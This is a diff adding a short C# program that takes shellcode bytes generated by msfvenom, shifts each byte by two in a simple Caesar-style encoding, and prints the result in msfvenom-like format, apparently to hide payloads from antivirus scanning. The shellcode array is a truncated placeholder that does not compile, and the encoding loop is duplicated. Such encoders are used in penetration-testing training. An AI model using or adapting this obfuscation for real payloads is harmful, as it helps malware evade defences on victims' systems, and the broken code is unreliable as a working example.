@@ -1,0 +1,48 @@
+using System;
+using System.Text;
+
+namespace Helper
+{
+    class Program
+    {
+        static void Main(string[] args)
+        {
+            // Paste your raw shellcode bytes here, e.g.:
+            byte[] buf = new byte[895] {0xfc,0x48,0x83,0xe4,0xf0,0xe8,
+0xcc,0x00,0x00,0x00,0x41,0x51,0x41,0x50,0x52,0x4....32bit or 64 bit csharp shellcode from msfvenom};
+            // ... rest of shellcode bytes ...
+
+
+            byte[] encoded = new byte[buf.Length];
+
+            // Caesar cipher +2 encryption
+            for (int i = 0; i<buf.Length; i++)
+            {
+                encoded[i] = (byte) (((uint) buf[i] + 2) & 0xFF);
+            }
+
+    // Convert encrypted shellcode to string format like msfvenom output
+
+    
+       for(int i = 0; i<buf.Length; i++)
+      {
+      encoded[i] = (byte) (((uint) buf[i] + 2) & 0xFF);
+      }
+
+uint counter = 0;
+
+StringBuilder hex = new StringBuilder(encoded.Length * 2);
+foreach (byte b in encoded)
+{
+    hex.AppendFormat("{0:D}, ", b);
+    counter++;
+    if (counter % 50 == 0)
+    {
+        hex.AppendFormat("_{0}", Environment.NewLine);
+    }
+}
+Console.WriteLine("The payload is: " + hex.ToString());
+      
+	  }
+    }
+}
